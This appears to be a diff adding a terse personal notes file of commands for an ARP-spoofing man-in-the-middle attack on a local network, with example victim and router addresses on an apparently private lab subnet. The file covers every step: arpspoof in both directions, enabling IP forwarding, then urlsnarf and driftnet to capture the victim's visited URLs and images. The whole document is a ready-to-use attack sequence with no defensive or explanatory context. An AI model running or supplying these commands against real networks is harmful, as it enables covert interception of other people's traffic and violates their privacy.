@@ -1,0 +1,19 @@
+arpspoof -i[Network Interface] -t [victim ip] [Router Ip]
+
+arpspoof  -i eth0 -t 192.168.163.128 192.168.163.2
+
+arpspoof  -i eth0 -t 192.168.163.2 192.168.163.128
+ex
+
+arpspoof -i (wifi(wlan0(internal) or wlan1(external)) or eth0 or eth1)
+
+1)arpspoof -i eth0 -t 192.168.163.130 192.168.163.2
+
+2)arpspoof -i eth0 -t 192.168.163.2 192.168.163.130 
+
+3)echo 1 > /proc/sys/net/ipv4/ip_forward
+sysctl -w net.ipv4.ip_forward=1
+
+4)urlsnarf -i eth0(sniff urls)
+
+5)driftnet -i eth0(image)
